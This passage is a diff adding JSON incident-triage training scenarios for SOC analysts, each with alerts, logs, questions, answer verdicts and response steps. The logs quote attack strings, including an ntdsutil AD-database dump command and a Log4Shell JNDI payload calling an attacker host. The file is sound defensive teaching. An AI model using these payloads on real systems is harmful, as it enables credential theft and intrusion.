@@ -1,0 +1,1422 @@
+[
+ {
+  "id": "NX07",
+  "title": "Someone copied the domain's password database",
+  "lead": "Tier 3, 02:15. A DC reports a volume shadow copy and a file copy from a non-admin workstation.",
+  "src": "SIEM · DC-01",
+  "alert": [
+   [
+    "ALERT",
+    "DC-401  ntds.dit accessed via shadow copy"
+   ],
+   [
+    "SEVERITY",
+    "CRITICAL"
+   ],
+   [
+    "TIME",
+    "2027-04-13 02:12:30 UTC"
+   ],
+   [
+    "HOST",
+    "DC-01"
+   ],
+   [
+    "USER",
+    "CORP\\adm-backup2"
+   ],
+   [
+    "COMMAND",
+    "ntdsutil \"ac i ntds\" ifm create full C:\\Temp\\x"
+   ],
+   [
+    "SOURCE",
+    "remote session from WS-IT-07 (10.20.9.7)"
+   ],
+   [
+    "FILES",
+    "ntds.dit + SYSTEM hive written"
+   ],
+   [
+    "NEXT",
+    "7z archive created, uploaded to 203.0.113.55"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "FILE",
+    "ntds.dit",
+    "All domain password hashes"
+   ],
+   [
+    "FILE",
+    "SYSTEM hive",
+    "Needed to decrypt ntds.dit"
+   ],
+   [
+    "IP",
+    "203.0.113.55",
+    "External upload target"
+   ],
+   [
+    "USER",
+    "adm-backup2",
+    "Admin used out of hours"
+   ]
+  ],
+  "tasks": [
+   "Why is this a domain-wide event?",
+   "What must be reset, and in what order?",
+   "What would you check first on WS-IT-07?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "IFM snapshot, archive, upload",
+   "l": "DC-01 process and file events.",
+   "win": "Sysmon · DC-01",
+   "vname": "EDR · DC-01",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "event",
+    "detail"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "02:12:30",
+     "process",
+     "ntdsutil ifm create full"
+    ],
+    [
+     "02:13:48",
+     "file",
+     "ntds.dit + SYSTEM → C:\\Temp\\x"
+    ],
+    [
+     "02:14:20",
+     "process",
+     "7z a x.7z"
+    ],
+    [
+     "02:15:02",
+     "network",
+     "upload 203.0.113.55:443 · 410 MB"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "ntds.dit plus the SYSTEM hive gives the attacker every password hash. Treat the whole domain as compromised.",
+  "verdict": [
+   "TP",
+   "NTDS.dit theft via ntdsutil IFM with exfiltration"
+  ],
+  "why": "An admin account copied the AD database and registry hive, archived them and uploaded them externally. Offline cracking or pass-the-hash is now possible for every account.",
+  "path": [
+   [
+    "CONTAIN",
+    "Disable adm-backup2; isolate WS-IT-07; block the IP."
+   ],
+   [
+    "ESCALATE",
+    "Major incident: domain compromise."
+   ],
+   [
+    "RESET",
+    "krbtgt twice (with gap), then privileged and service accounts, then all users."
+   ],
+   [
+    "SCOPE",
+    "How was adm-backup2 used from WS-IT-07 earlier?"
+   ],
+   [
+    "HUNT",
+    "Golden-ticket and DCSync indicators in the last 90 days."
+   ],
+   [
+    "REPORT",
+    "Legal and management: all credentials exposed."
+   ]
+  ],
+  "mitre": [
+   "T1003.003 NTDS",
+   "T1560.001 Archive via utility",
+   "T1567 Exfiltration over web service"
+  ],
+  "lesson": "ntds.dit leaving the DC means every credential is burned. Reset order matters: krbtgt first.",
+  "ar": "الحكم TP: حد نسخ ntds.dit والـ SYSTEM hive بـ ntdsutil وضغطهم ورفعهم لـ IP خارجي. ده معناه كل هاشات الدومين اتسرقت. نعزل الجهاز ونقفل الحساب، نصعّد كحادث كبير، ونعمل reset لـ krbtgt مرتين بعدين باقي الحسابات.",
+  "ed": "a",
+  "cat": "Active Directory Deep Dive",
+  "tier": 2,
+  "n": 10,
+  "rawsrc": "Sysmon · DC-01",
+  "raw": [
+   "02:12:30 Image=ntdsutil.exe CommandLine=ntdsutil \"ac i ntds\" ifm \"create full C:\\Temp\\x\" q q",
+   "02:15:02 Network 10.10.1.10 -> 203.0.113.55:443 bytes=410MB"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "DC events",
+   "l": "Raw events.",
+   "win": "Sysmon · DC-01",
+   "lines": [
+    "02:12:30 Image=ntdsutil.exe CommandLine=ntdsutil \"ac i ntds\" ifm \"create full C:\\Temp\\x\" q q",
+    "02:15:02 Network 10.10.1.10 -> 203.0.113.55:443 bytes=410MB"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "CRITICAL",
+  "rule": "DC-401  ntds.dit accessed via shadow copy",
+  "rel": [],
+  "ttp": [
+   [
+    "T1003.003",
+    "Credential Access",
+    "NTDS",
+    1
+   ],
+   [
+    "T1560.001",
+    "Collection",
+    "Archive via utility",
+    1
+   ],
+   [
+    "T1567",
+    "Exfiltration",
+    "Exfiltration over web service",
+    1
+   ]
+  ],
+  "grp": "Active Directory Deep Dive",
+  "tags": [
+   "L3",
+   "SIEM",
+   "Credential Access",
+   "Exfiltration"
+  ]
+ },
+ {
+  "id": "NX08",
+  "title": "A domain controller that agreed to an empty password",
+  "lead": "Tier 3, 11:30. Many 4742 and 5805 events appear on a DC for its own machine account.",
+  "src": "SIEM · DC-02",
+  "alert": [
+   [
+    "ALERT",
+    "DC-512  Netlogon secure channel failures + machine account password changed"
+   ],
+   [
+    "SEVERITY",
+    "CRITICAL"
+   ],
+   [
+    "TIME",
+    "2027-04-14 11:27:10 UTC"
+   ],
+   [
+    "HOST",
+    "DC-02"
+   ],
+   [
+    "USER",
+    "ANONYMOUS LOGON"
+   ],
+   [
+    "EVENT",
+    "5805 Netlogon authentication failed, repeated hundreds of times"
+   ],
+   [
+    "EVENT",
+    "4742 DC-02$ password changed by ANONYMOUS LOGON"
+   ],
+   [
+    "SOURCE",
+    "10.20.9.7"
+   ],
+   [
+    "NEXT",
+    "DCSync from 10.20.9.7 using DC-02$"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "EVENT",
+    "5805 × 600",
+    "Brute-force of the Netlogon handshake"
+   ],
+   [
+    "ACCOUNT",
+    "DC-02$",
+    "DC machine account"
+   ],
+   [
+    "IP",
+    "10.20.9.7",
+    "Workstation"
+   ],
+   [
+    "EVENT",
+    "4742",
+    "Machine password reset by anonymous"
+   ]
+  ],
+  "tasks": [
+   "Why does a machine-account change by ANONYMOUS LOGON matter?",
+   "What happens after DC-02$ is owned?",
+   "What fixes the root cause?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Spray, reset, DCSync",
+   "l": "DC-02 and DC-01 events.",
+   "win": "DC-02 System / Security",
+   "vname": "SIEM · DC events",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "event",
+    "detail"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "11:26:01",
+     "5805",
+     "600 failures from 10.20.9.7"
+    ],
+    [
+     "11:27:10",
+     "4742",
+     "DC-02$ password changed (ANONYMOUS)"
+    ],
+    [
+     "11:28:40",
+     "4662",
+     "DS-Replication-Get-Changes-All by DC-02$"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "An anonymous caller reset a DC machine password after many Netlogon failures. This is the Zerologon exploit pattern, and DCSync followed.",
+  "verdict": [
+   "TP",
+   "Zerologon exploitation followed by DCSync"
+  ],
+  "why": "The attacker abused the Netlogon flaw to reset the DC password, then used the DC account to replicate all hashes.",
+  "path": [
+   [
+    "CONTAIN",
+    "Isolate 10.20.9.7; protect the DCs."
+   ],
+   [
+    "VERIFY",
+    "Patch and enforcement mode status of Netlogon on all DCs."
+   ],
+   [
+    "ESCALATE",
+    "Domain compromise: IR lead."
+   ],
+   [
+    "RESET",
+    "DC machine accounts, krbtgt twice, privileged accounts."
+   ],
+   [
+    "HUNT",
+    "Other sources of 5805 bursts."
+   ],
+   [
+    "FIX",
+    "Enforce secure channel; enable Netlogon logging."
+   ]
+  ],
+  "mitre": [
+   "T1210 Exploitation of remote services",
+   "T1003.006 DCSync"
+  ],
+  "lesson": "Hundreds of Netlogon failures then a machine-account reset is the shape of Zerologon. Patch status decides the severity.",
+  "ar": "الحكم TP: مئات أخطاء Netlogon من جهاز واحد وبعدها ANONYMOUS غيّر باسورد حساب الـ DC، ثم DCSync. ده نمط Zerologon. نعزل الجهاز، نتأكد من الباتش والـ enforcement على كل الـ DCs، ونعمل reset للحسابات الحساسة.",
+  "ed": "a",
+  "cat": "Active Directory Deep Dive",
+  "tier": 2,
+  "n": 11,
+  "rawsrc": "DC-02 System / Security",
+  "raw": [
+   "11:26:01 5805 The session setup from the computer failed ... (x600) src=10.20.9.7",
+   "11:27:10 4742 DC-02$ changed by ANONYMOUS LOGON",
+   "11:28:40 4662 Properties=DS-Replication-Get-Changes-All Subject=DC-02$"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Events",
+   "l": "Raw events.",
+   "win": "DC-02 System / Security",
+   "lines": [
+    "11:26:01 5805 The session setup from the computer failed ... (x600) src=10.20.9.7",
+    "11:27:10 4742 DC-02$ changed by ANONYMOUS LOGON",
+    "11:28:40 4662 Properties=DS-Replication-Get-Changes-All Subject=DC-02$"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "CRITICAL",
+  "rule": "DC-512  Netlogon secure channel failures + machine account password changed",
+  "rel": [],
+  "ttp": [
+   [
+    "T1210",
+    "Lateral Movement",
+    "Exploitation of remote services",
+    1
+   ],
+   [
+    "T1003.006",
+    "Credential Access",
+    "DCSync",
+    1
+   ]
+  ],
+  "grp": "Active Directory Deep Dive",
+  "tags": [
+   "L3",
+   "SIEM",
+   "Lateral Movement",
+   "Credential Access"
+  ]
+ },
+ {
+  "id": "NX09",
+  "title": "Responder answered a name nobody owns",
+  "lead": "Tier 2, 09:50. A user's hash was relayed to a file server.",
+  "src": "SIEM · IDS + file server",
+  "alert": [
+   [
+    "ALERT",
+    "IDS-77  LLMNR/NBT-NS poisoning response from a workstation"
+   ],
+   [
+    "SEVERITY",
+    "HIGH"
+   ],
+   [
+    "TIME",
+    "2027-04-15 09:47:00 UTC"
+   ],
+   [
+    "HOST",
+    "FS-01 / WS-SALES-11"
+   ],
+   [
+    "USER",
+    "CORP\\a.nabil"
+   ],
+   [
+    "POISON",
+    "10.20.5.77 answered LLMNR for 'fileshare1'"
+   ],
+   [
+    "AUTH",
+    "NTLM from 10.20.5.77 to FS-01 as a.nabil"
+   ],
+   [
+    "SIGNING",
+    "SMB signing not required on FS-01"
+   ],
+   [
+    "DEVICE",
+    "10.20.5.77 is an unmanaged laptop"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "IP",
+    "10.20.5.77",
+    "Unmanaged · poisons name queries"
+   ],
+   [
+    "HOST",
+    "FS-01",
+    "SMB signing off"
+   ],
+   [
+    "USER",
+    "a.nabil",
+    "Typed a wrong share name"
+   ],
+   [
+    "PROTO",
+    "LLMNR",
+    "Enabled by default"
+   ]
+  ],
+  "tasks": [
+   "Why did a typo create a risk?",
+   "Which two settings remove this attack?",
+   "What do you do with 10.20.5.77?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Wrong name, fake answer, relayed login",
+   "l": "Network and file server events.",
+   "win": "IDS + FS-01 Security log",
+   "vname": "SIEM · timeline",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "source",
+    "event"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "09:46:50",
+     "DNS",
+     "a.nabil asks for 'fileshare1' (NXDOMAIN)"
+    ],
+    [
+     "09:46:51",
+     "LLMNR",
+     "10.20.5.77 replies"
+    ],
+    [
+     "09:47:00",
+     "FS-01",
+     "NTLM logon a.nabil from 10.20.5.77"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "The client fell back to LLMNR and the attacker replied. The credentials were relayed because SMB signing is not enforced.",
+  "verdict": [
+   "TP",
+   "LLMNR poisoning with NTLM relay to a file server"
+  ],
+  "why": "A mistyped name triggered LLMNR; a rogue host answered and relayed the login to FS-01 which accepts unsigned SMB.",
+  "path": [
+   [
+    "CONTAIN",
+    "Find and isolate 10.20.5.77 (switch port)."
+   ],
+   [
+    "SCOPE",
+    "What did a.nabil's session access on FS-01?"
+   ],
+   [
+    "RESET",
+    "a.nabil credentials."
+   ],
+   [
+    "FIX",
+    "Disable LLMNR/NBT-NS; require SMB signing."
+   ],
+   [
+    "DETECT",
+    "Alert on LLMNR replies from non-server hosts."
+   ],
+   [
+    "AWARE",
+    "Tell the user, no blame."
+   ]
+  ],
+  "mitre": [
+   "T1557.001 LLMNR/NBT-NS poisoning and SMB relay"
+  ],
+  "lesson": "Two settings (LLMNR off, SMB signing on) remove most of this attack class.",
+  "ar": "الحكم TP: اليوزر كتب اسم شير غلط، جهاز مش مُدار رد على LLMNR واتعمل relay للـ NTLM على FS-01 لأن SMB signing مش مفعّل. نعزل الجهاز، نغيّر باسورد اليوزر، ونقفل LLMNR ونفعّل الـ signing.",
+  "ed": "a",
+  "cat": "Active Directory Deep Dive",
+  "tier": 2,
+  "n": 12,
+  "rawsrc": "IDS + FS-01 Security log",
+  "raw": [
+   "09:46:51 LLMNR response from 10.20.5.77 for fileshare1",
+   "09:47:00 4624 LogonType=3 NTLM a.nabil src=10.20.5.77 target=FS-01"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Events",
+   "l": "Raw events.",
+   "win": "IDS + FS-01 Security log",
+   "lines": [
+    "09:46:51 LLMNR response from 10.20.5.77 for fileshare1",
+    "09:47:00 4624 LogonType=3 NTLM a.nabil src=10.20.5.77 target=FS-01"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "HIGH",
+  "rule": "IDS-77  LLMNR/NBT-NS poisoning response from a workstation",
+  "rel": [],
+  "ttp": [
+   [
+    "T1557.001",
+    "Credential Access",
+    "LLMNR/NBT-NS poisoning and SMB relay",
+    1
+   ]
+  ],
+  "grp": "Active Directory Deep Dive",
+  "tags": [
+   "L2",
+   "IDS",
+   "Credential Access"
+  ]
+ },
+ {
+  "id": "NX10",
+  "title": "A log line that made the server call home",
+  "lead": "Tier 2, 15:05. WAF logs show odd ${...} strings in headers, then an outbound LDAP connection.",
+  "src": "WAF + firewall",
+  "alert": [
+   [
+    "ALERT",
+    "WAF-909  JNDI lookup pattern in User-Agent"
+   ],
+   [
+    "SEVERITY",
+    "CRITICAL"
+   ],
+   [
+    "TIME",
+    "2027-04-16 15:02:00 UTC"
+   ],
+   [
+    "HOST",
+    "APP-JV-03 (10.30.3.21)"
+   ],
+   [
+    "USER",
+    "svc_app"
+   ],
+   [
+    "HEADER",
+    "User-Agent: ${jndi:ldap://198.51.100.9:1389/a}"
+   ],
+   [
+    "OUTBOUND",
+    "APP-JV-03 → 198.51.100.9:1389 (LDAP)"
+   ],
+   [
+    "NEXT",
+    "java spawned curl, then /tmp/.x executed"
+   ],
+   [
+    "APP",
+    "internal Java app with logging library, not yet patched"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "STRING",
+    "${jndi:ldap://…}",
+    "Log4Shell-style lookup"
+   ],
+   [
+    "IP",
+    "198.51.100.9",
+    "Attacker LDAP server"
+   ],
+   [
+    "PROC",
+    "java → curl → /tmp/.x",
+    "Post-exploit payload"
+   ],
+   [
+    "HOST",
+    "APP-JV-03",
+    "Vulnerable library version"
+   ]
+  ],
+  "tasks": [
+   "Why does an outbound LDAP connection prove more than the WAF alert?",
+   "What do you preserve?",
+   "How do you find other vulnerable servers?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Request, callback, payload",
+   "l": "WAF, firewall and EDR events.",
+   "win": "WAF + EDR",
+   "vname": "SIEM · timeline",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "source",
+    "event"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "15:02:00",
+     "WAF",
+     "User-Agent with jndi:ldap"
+    ],
+    [
+     "15:02:01",
+     "FW",
+     "APP-JV-03 → 198.51.100.9:1389"
+    ],
+    [
+     "15:02:04",
+     "EDR",
+     "java → curl → /tmp/.x"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "The WAF alert alone is a probe; the outbound LDAP callback and child processes show it worked.",
+  "verdict": [
+   "TP",
+   "Log4Shell exploitation with payload execution"
+  ],
+  "why": "The vulnerable logging library resolved the injected string, called the attacker, and then ran a downloaded payload.",
+  "path": [
+   [
+    "TRIAGE",
+    "Callback + child process = success."
+   ],
+   [
+    "PRESERVE",
+    "/tmp/.x, logs, memory."
+   ],
+   [
+    "CONTAIN",
+    "Isolate APP-JV-03; block the IP."
+   ],
+   [
+    "SCOPE",
+    "Search all WAF logs for jndi patterns and outbound 1389/389."
+   ],
+   [
+    "FIX",
+    "Patch or remove the library; set mitigation flag."
+   ],
+   [
+    "HUNT",
+    "Persistence on the host and lateral movement."
+   ]
+  ],
+  "mitre": [
+   "T1190 Exploit public-facing application",
+   "T1105 Ingress tool transfer"
+  ],
+  "lesson": "For injection alerts, look for the callback and the child process. Those prove exploitation.",
+  "ar": "الحكم TP: الـ WAF شاف jndi في الـ User-Agent، وبعدها السيرفر اتصل بـ LDAP خارجي وjava شغّل curl وملف في /tmp. ده Log4Shell ناجح. نحفظ الملف والميموري، نعزل السيرفر، ونبحث عن نفس النمط في كل الـ WAF logs.",
+  "ed": "a",
+  "cat": "Web, API & Supply Chain",
+  "tier": 2,
+  "n": 10,
+  "rawsrc": "WAF + EDR",
+  "raw": [
+   "15:02:00 GET /api/v1/ UA=${jndi:ldap://198.51.100.9:1389/a} 200",
+   "15:02:04 ProcessCreate curl parent=java.exe -o /tmp/.x"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Events",
+   "l": "Raw events.",
+   "win": "WAF + EDR",
+   "lines": [
+    "15:02:00 GET /api/v1/ UA=${jndi:ldap://198.51.100.9:1389/a} 200",
+    "15:02:04 ProcessCreate curl parent=java.exe -o /tmp/.x"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "CRITICAL",
+  "rule": "WAF-909  JNDI lookup pattern in User-Agent",
+  "rel": [],
+  "ttp": [
+   [
+    "T1190",
+    "Initial Access",
+    "Exploit public-facing application",
+    1
+   ],
+   [
+    "T1105",
+    "Command and Control",
+    "Ingress tool transfer",
+    1
+   ]
+  ],
+  "grp": "Web, API & Supply Chain",
+  "tags": [
+   "L2",
+   "WAF",
+   "Initial Access"
+  ]
+ },
+ {
+  "id": "NX11",
+  "title": "The VPN gateway itself is the intruder's door",
+  "lead": "Tier 3, 07:40. A firewall/VPN appliance shows an unknown admin and a config export.",
+  "src": "Appliance logs · SIEM",
+  "alert": [
+   [
+    "ALERT",
+    "FW-ADM-3  New local admin + config download on VPN appliance"
+   ],
+   [
+    "SEVERITY",
+    "CRITICAL"
+   ],
+   [
+    "TIME",
+    "2027-04-17 07:35:00 UTC"
+   ],
+   [
+    "HOST",
+    "VPN-GW-01 (edge)"
+   ],
+   [
+    "USER",
+    "admin_tmp (new)"
+   ],
+   [
+    "EVENT",
+    "unauthenticated request to management path from 203.0.113.140"
+   ],
+   [
+    "EVENT",
+    "local admin 'admin_tmp' created, no change ticket"
+   ],
+   [
+    "EVENT",
+    "running configuration downloaded"
+   ],
+   [
+    "VERSION",
+    "firmware has a known exploited vulnerability, patch pending"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "IP",
+    "203.0.113.140",
+    "External · hits management path"
+   ],
+   [
+    "USER",
+    "admin_tmp",
+    "New · no ticket"
+   ],
+   [
+    "FILE",
+    "running-config",
+    "Contains VPN users and secrets"
+   ],
+   [
+    "DEVICE",
+    "VPN-GW-01",
+    "Edge · no EDR on it"
+   ]
+  ],
+  "tasks": [
+   "Why can't EDR help here?",
+   "What secrets are in the config?",
+   "What is the safe order: patch, rebuild or reset?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Exploit, new admin, config export",
+   "l": "Appliance audit log.",
+   "win": "Appliance audit log",
+   "vname": "APPLIANCE · AUDIT",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "event",
+    "detail"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "07:35:00",
+     "web",
+     "unauth request /mgmt/… from 203.0.113.140"
+    ],
+    [
+     "07:35:20",
+     "admin",
+     "user admin_tmp created"
+    ],
+    [
+     "07:36:05",
+     "config",
+     "running-config downloaded"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "Edge devices are targeted because they sit outside EDR. A new admin plus config download means the attacker likely holds the VPN secrets.",
+  "verdict": [
+   "TP",
+   "Edge VPN appliance exploited; admin created and config stolen"
+  ],
+  "why": "An exposed management path was abused to create an admin and export configuration, including credentials.",
+  "path": [
+   [
+    "CONTAIN",
+    "Restrict management access; block the IP."
+   ],
+   [
+    "PRESERVE",
+    "Export logs/config before changes; vendor integrity check."
+   ],
+   [
+    "ESCALATE",
+    "IR lead and network owner."
+   ],
+   [
+    "RESET",
+    "VPN, LDAP bind and local credentials; certificates and PSKs."
+   ],
+   [
+    "HUNT",
+    "VPN logons by stolen accounts; internal scans from VPN pool."
+   ],
+   [
+    "FIX",
+    "Patch/upgrade, then verify; consider a rebuild."
+   ]
+  ],
+  "mitre": [
+   "T1190 Exploit public-facing application",
+   "T1136.001 Local account",
+   "T1552 Unsecured credentials"
+  ],
+  "lesson": "If the edge device is compromised, assume its secrets are too. Reset, then patch, then verify.",
+  "ar": "الحكم TP: جهاز الـ VPN اتستغل: طلب بدون auth لمسار الإدارة، مستخدم أدمن جديد، وتنزيل الـ config. الجهاز مفيهوش EDR فالدليل في الـ logs بس. نحفظ اللوجات، نغيّر كل الأسرار اللي في الـ config، ونراجع دخول الـ VPN بالحسابات دي.",
+  "ed": "a",
+  "cat": "Web, API & Supply Chain",
+  "tier": 2,
+  "n": 11,
+  "rawsrc": "Appliance audit log",
+  "raw": [
+   "07:35:00 mgmt GET /mgmt/... src=203.0.113.140 auth=none 200",
+   "07:35:20 user add admin_tmp role=admin",
+   "07:36:05 config export running-config"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Audit log",
+   "l": "Raw events.",
+   "win": "Appliance audit log",
+   "lines": [
+    "07:35:00 mgmt GET /mgmt/... src=203.0.113.140 auth=none 200",
+    "07:35:20 user add admin_tmp role=admin",
+    "07:36:05 config export running-config"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "CRITICAL",
+  "rule": "FW-ADM-3  New local admin + config download on VPN appliance",
+  "rel": [],
+  "ttp": [
+   [
+    "T1190",
+    "Initial Access",
+    "Exploit public-facing application",
+    1
+   ],
+   [
+    "T1136.001",
+    "Persistence",
+    "Local account",
+    1
+   ],
+   [
+    "T1552",
+    "Credential Access",
+    "Unsecured credentials",
+    1
+   ]
+  ],
+  "grp": "Web, API & Supply Chain",
+  "tags": [
+   "L3",
+   "Edge",
+   "Initial Access",
+   "Persistence"
+  ]
+ },
+ {
+  "id": "NX12",
+  "title": "Fifty approval prompts and one tired user",
+  "lead": "Tier 1, 08:20. A user reports many Okta push notifications and then approved one.",
+  "src": "Okta System Log",
+  "alert": [
+   [
+    "ALERT",
+    "OKTA-12  Multiple MFA push denials then success from new country"
+   ],
+   [
+    "SEVERITY",
+    "HIGH"
+   ],
+   [
+    "TIME",
+    "2027-04-18 08:11:00 UTC"
+   ],
+   [
+    "HOST",
+    "Okta (SSO)"
+   ],
+   [
+    "USER",
+    "m.hany"
+   ],
+   [
+    "PUSH",
+    "47 pushes in 20 min, 46 denied or ignored"
+   ],
+   [
+    "RESULT",
+    "1 push approved at 08:11"
+   ],
+   [
+    "LOGIN",
+    "from 203.0.113.88 (new country)"
+   ],
+   [
+    "NEXT",
+    "new MFA factor enrolled 08:14"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "USER",
+    "m.hany",
+    "Reported prompts"
+   ],
+   [
+    "IP",
+    "203.0.113.88",
+    "New country · hosting"
+   ],
+   [
+    "EVENT",
+    "factor enroll",
+    "Attacker persistence"
+   ],
+   [
+    "EVENT",
+    "47 pushes",
+    "MFA fatigue"
+   ]
+  ],
+  "tasks": [
+   "Why is the approval the dangerous moment?",
+   "What do you revoke?",
+   "What control stops this pattern?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Pushes, approval, new factor",
+   "l": "Okta system log for m.hany.",
+   "win": "Okta System Log",
+   "vname": "OKTA · SYSTEM LOG",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "event",
+    "detail"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "07:51–08:10",
+     "push.denied/ignored",
+     "46 events"
+    ],
+    [
+     "08:11:00",
+     "push.approved",
+     "from 203.0.113.88"
+    ],
+    [
+     "08:14:30",
+     "factor.enroll",
+     "new phone factor"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "The user was worn down and approved once. The attacker then added their own factor to keep access.",
+  "verdict": [
+   "TP",
+   "MFA fatigue attack with persistence via new factor"
+  ],
+  "why": "Repeated pushes after a stolen password; one approval gave access and the attacker enrolled a new factor.",
+  "path": [
+   [
+    "TRIAGE",
+    "Many denies + approve + new factor."
+   ],
+   [
+    "CONTAIN",
+    "Revoke sessions and tokens; remove the new factor."
+   ],
+   [
+    "RESET",
+    "Password; re-enroll MFA."
+   ],
+   [
+    "SCOPE",
+    "Apps accessed from 203.0.113.88."
+   ],
+   [
+    "FIX",
+    "Number-matching / phishing-resistant MFA; push limits."
+   ],
+   [
+    "AWARE",
+    "Tell the user: deny and report unexpected prompts."
+   ]
+  ],
+  "mitre": [
+   "T1621 MFA request generation",
+   "T1556.006 Modify authentication process: MFA"
+  ],
+  "lesson": "After an approval from a new place, always check for a newly enrolled factor.",
+  "ar": "الحكم TP: 47 إشعار push واليوزر وافق على واحد من دولة جديدة، وبعدها اتضاف factor جديد. نلغي الـ sessions ونشيل الـ factor الجديد ونغيّر الباسورد، ونفعّل number matching.",
+  "ed": "a",
+  "cat": "Cloud & SaaS Triage",
+  "tier": 1,
+  "n": 9,
+  "rawsrc": "Okta System Log",
+  "raw": [
+   "08:11:00 user.mfa.okta_verify.push approved ip=203.0.113.88",
+   "08:14:30 user.mfa.factor.activate m.hany factor=push"
+  ],
+  "view2": {
+   "k": "code",
+   "t": "Log",
+   "l": "Raw events.",
+   "win": "Okta System Log",
+   "lines": [
+    "08:11:00 user.mfa.okta_verify.push approved ip=203.0.113.88",
+    "08:14:30 user.mfa.factor.activate m.hany factor=push"
+   ],
+   "hl": [
+    0
+   ]
+  },
+  "sev": "HIGH",
+  "rule": "OKTA-12  Multiple MFA push denials then success from new country",
+  "rel": [],
+  "ttp": [
+   [
+    "T1621",
+    "Credential Access",
+    "MFA request generation",
+    1
+   ],
+   [
+    "T1556.006",
+    "Persistence",
+    "Modify authentication process: MFA",
+    1
+   ]
+  ],
+  "grp": "Cloud & SaaS Triage",
+  "tags": [
+   "L1",
+   "Okta",
+   "Credential Access"
+  ]
+ },
+ {
+  "id": "NX13",
+  "title": "A service account key that traveled to another continent",
+  "lead": "Tier 2, 13:00. Cloud audit logs show a GCP service account key used from a new IP.",
+  "src": "GCP Cloud Audit Logs",
+  "alert": [
+   [
+    "ALERT",
+    "GCP-44  Service account key used from unusual IP + new key created"
+   ],
+   [
+    "SEVERITY",
+    "HIGH"
+   ],
+   [
+    "TIME",
+    "2027-04-19 12:55:00 UTC"
+   ],
+   [
+    "HOST",
+    "project: prod-data"
+   ],
+   [
+    "USER",
+    "svc-etl@prod-data.iam"
+   ],
+   [
+    "CALL",
+    "storage.objects.list from 198.51.100.77"
+   ],
+   [
+    "CALL",
+    "iam.serviceAccountKeys.create (new key)"
+   ],
+   [
+    "CALL",
+    "storage.objects.get on bucket prod-exports"
+   ],
+   [
+    "NOTE",
+    "key is 14 months old, found in a public repo"
+   ]
+  ],
+  "hl": [
+   5,
+   6,
+   7,
+   8
+  ],
+  "obs": [
+   [
+    "IP",
+    "198.51.100.77",
+    "Not a corporate range"
+   ],
+   [
+    "KEY",
+    "svc-etl key",
+    "14 months old, long-lived"
+   ],
+   [
+    "BUCKET",
+    "prod-exports",
+    "Customer exports"
+   ],
+   [
+    "EVENT",
+    "serviceAccountKeys.create",
+    "Persistence"
+   ]
+  ],
+  "tasks": [
+   "Why is a long-lived key worse than a token?",
+   "What persistence did the attacker add?",
+   "What do you disable first?"
+  ],
+  "view": {
+   "k": "table",
+   "t": "Old key, new IP, new key",
+   "l": "Audit log for svc-etl.",
+   "win": "GCP Cloud Audit Logs",
+   "vname": "GCP · AUDIT LOG",
+   "filter": "last 30 min",
+   "cols": [
+    "time",
+    "method",
+    "detail"
+   ],
+   "ws": [
+    1,
+    1,
+    1
+   ],
+   "rows": [
+    [
+     "12:55:00",
+     "storage.objects.list",
+     "198.51.100.77"
+    ],
+    [
+     "12:57:10",
+     "serviceAccountKeys.create",
+     "new key id …a91"
+    ],
+    [
+     "12:58:30",
+     "storage.objects.get",
+     "prod-exports (312 objects)"
+    ]
+   ],
+   "hl": [
+    0,
+    1
+   ]
+  },
+  "notice": "The leaked key worked from anywhere. The new key means the attacker can keep access even after the old key is removed.",
+  "verdict": [
+   "TP",
+   "Leaked GCP service account key used for data access and key persistence"
+  ],
+  "why": "A static key from a public repo accessed a data bucket and created another key.",
+  "path": [
+   [
+    "CONTAIN",
+    "Disable both keys and the service account if possible."
+   ],
+   [
+    "SCOPE",
+    "All calls by the account in the last 30 days."
